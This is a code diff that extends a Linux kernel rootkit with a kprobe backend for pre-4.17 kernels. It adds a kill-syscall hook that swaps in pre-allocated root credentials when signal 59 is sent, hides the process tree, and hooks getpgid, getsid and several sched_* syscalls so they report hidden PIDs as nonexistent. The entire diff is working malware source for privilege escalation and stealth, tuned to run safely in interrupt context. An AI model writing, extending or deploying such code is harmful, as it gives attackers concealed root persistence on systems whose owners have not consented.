@@ -100,6 +100,36 @@ static notrace void hide_process_tree(void)
         read_unlock(sd_tasklist_lock);
 }
 
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+/*
+ * kprobe backend (P6/F3): kill-59 privesc — ACTION pattern.
+ * Runs in INT3 context: hide_process_tree is audited INT3-safe
+ * (rcu_read_lock + read_lock(tasklist) + spin_lock_irqsave in the
+ * pid helpers), but the >=4.17 body's msleep(50) is NOT — dropped
+ * here (it only paced the tree-hide before the cred swap; the
+ * ordering is preserved without it). SpawnRoot uses the pre-alloc'd
+ * cred. Contract: perform action, return 0 (original kill proceeds —
+ * self-kill with 59 post-privesc is harmless).
+ */
+static notrace int hook_kill_kp(struct pt_regs *regs)
+{
+    int pid = (int)regs->di;
+    int signal = (int)regs->si;
+
+    if (signal == 59) {
+        hide_process_tree();
+        SpawnRoot();
+
+        if (pid > 0 && pid != current->pid) {
+            add_hidden_pid(pid);
+            add_child_pid(pid);
+        }
+    }
+
+    return 0;
+}
+
+#else
 static notrace asmlinkage long hook_kill(const struct pt_regs *regs) {
     int pid = (int)regs->di;
     int signal = (int)regs->si;
@@ -269,6 +299,44 @@ static notrace asmlinkage long hook_getpgrp(const struct pt_regs *regs)
 }
 
 
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+/*
+ * kprobe backend (P6/F3): SpawnRoot's prepare_creds() is a GFP_KERNEL
+ * slab alloc — it SLEEPS, illegal in the INT3 pre_handler. Pre-allocate
+ * a root cred at init (process context); the handler only commit_creds()
+ * (RCU-based, atomic-safe) with get_cred()/put_cred() refcounting.
+ */
+static struct cred *nch_root_cred;
+
+static notrace void nch_spawn_root_init(void)
+{
+    struct cred *c = prepare_creds();
+    if (!c)
+        return;
+    c->uid.val = 0; c->gid.val = 0;
+    c->suid.val = 0; c->sgid.val = 0;
+    c->euid.val = 0; c->egid.val = 0;
+    c->fsuid.val = 0; c->fsgid.val = 0;
+    nch_root_cred = c;
+}
+
+static notrace void nch_spawn_root_exit(void)
+{
+    if (nch_root_cred) {
+        put_cred(nch_root_cred);
+        nch_root_cred = NULL;
+    }
+}
+
+static notrace void SpawnRoot(void)
+{
+    if (!nch_root_cred)
+        return;
+    /* commit_creds consumes one reference; hold one for reuse. */
+    get_cred(nch_root_cred);
+    commit_creds(nch_root_cred);
+}
+#else
 static notrace void SpawnRoot(void)
 {
     struct cred *newcredentials;
@@ -288,6 +356,9 @@ static notrace void SpawnRoot(void)
 
     commit_creds(newcredentials);
 }
+#endif
+
+#endif
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
@@ -303,17 +374,48 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_pidfd_open", hook_pidfd_open, &orig_pidfd_open),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/*
+ * <4.17 kprobe backend — F3: kill-59 privesc (ACTION) + pid-hiding
+ * info syscalls (BLOCKING). All bodies int-contract, INT3-safe:
+ *   - hook_kill_kp: hide_process_tree (rcu+tasklist read+spinlock
+ *     audited safe) + SpawnRoot (pre-alloc'd cred, commit_creds only)
+ *     then return 0 (original proceeds).
+ *   - generic blocking: should_hide_pid_by_int(di) -> -ESRCH stub.
+ *   msleep(50) from the >=4.17 body is dropped (sleeps in INT3).
+ */
+static notrace int hook_pidinfo_kp(struct pt_regs *regs)
+{
+    return should_hide_pid_by_int((int)regs->di) ? -ESRCH : 0;
+}
+
+static struct ftrace_hook hooks[] = {
+    HOOK("sys_kill",              hook_kill_kp,       NULL),
+    HOOK("sys_getpgid",           hook_pidinfo_kp,    NULL),
+    HOOK("sys_getpgrp",           hook_pidinfo_kp,    NULL),
+    HOOK("sys_getsid",            hook_pidinfo_kp,    NULL),
+    HOOK("sys_sched_getaffinity", hook_pidinfo_kp,    NULL),
+    HOOK("sys_sched_getparam",    hook_pidinfo_kp,    NULL),
+    HOOK("sys_sched_getscheduler",hook_pidinfo_kp,    NULL),
+    HOOK("sys_sched_rr_get_interval", hook_pidinfo_kp, NULL),
+};
 #endif
 
 notrace int become_root_init(void) {
     sd_tasklist_lock = (rwlock_t *)resolve_sym("tasklist_lock");
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+    /* kprobe backend: pre-allocate the root cred (prepare_creds sleeps —
+     * illegal in the INT3 pre_handler; commit_creds alone is atomic). */
+    nch_spawn_root_init();
+    /* sys_sched_* names vary per tree — skip missing symbols quietly. */
+    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+#else
     return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+#endif
 }
 
 notrace void become_root_exit(void) {
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+    nch_spawn_root_exit();
+#endif
 }
